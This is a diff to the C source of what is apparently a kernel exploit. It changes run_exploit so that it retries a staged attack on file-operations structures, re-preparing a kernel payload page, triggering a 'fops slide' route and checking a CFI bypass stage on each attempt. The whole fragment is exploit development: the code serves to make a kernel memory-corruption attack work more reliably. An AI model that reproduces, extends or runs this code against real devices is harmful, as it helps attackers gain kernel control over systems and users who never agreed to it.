@@ -1,5 +1,9 @@
 #include "common.h"
 
+#ifndef APP_FOPS_STAGE_ATTEMPTS
+#define APP_FOPS_STAGE_ATTEMPTS 1
+#endif
+
 #if !defined(APP_PHYS_P0_ORACLE) || !APP_PHYS_P0_ORACLE
 uint32_t f_wait;
 uint32_t f_pi_target;
@@ -625,16 +629,27 @@ int run_exploit(int argc, char **argv) {
   }
 #else
   start_p0_ref_keeper();
-  for (int attempt = 1; attempt <= 1; attempt++) {
+  for (int attempt = 1; attempt <= APP_FOPS_STAGE_ATTEMPTS; attempt++) {
+    if (attempt != 1) {
+      page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
+      if (!page_base) {
+        pr_warning("app fops fresh page unavailable attempt=%d/%d\n",
+                   attempt, APP_FOPS_STAGE_ATTEMPTS);
+        continue;
+      }
+      pr_info("app fops stage=prepare-return base=%016zx\n", page_base);
+      pr_info("app fops stage=trigger-enter base=%016zx\n", page_base);
+    }
     int triggered = app_trigger_fops_slide_route();
 #if !defined(APP_S928_STABLE_RACE) || !APP_S928_STABLE_RACE
     pr_info("app fops stage=trigger-return attempt=%d triggered=%d\n",
             attempt, triggered);
 #endif
     int verified = triggered && try_cfi_stage();
-    pr_info("app fops slide attempt=%d/1 triggered=%d verified=%d "
+    pr_info("app fops slide attempt=%d/%d triggered=%d verified=%d "
             "step=%d errno=%d\n",
-            attempt, triggered, verified, cfi_last_step, cfi_last_errno);
+            attempt, APP_FOPS_STAGE_ATTEMPTS, triggered, verified,
+            cfi_last_step, cfi_last_errno);
     if (verified || cfi_dirty_seen) {
       break;
     }
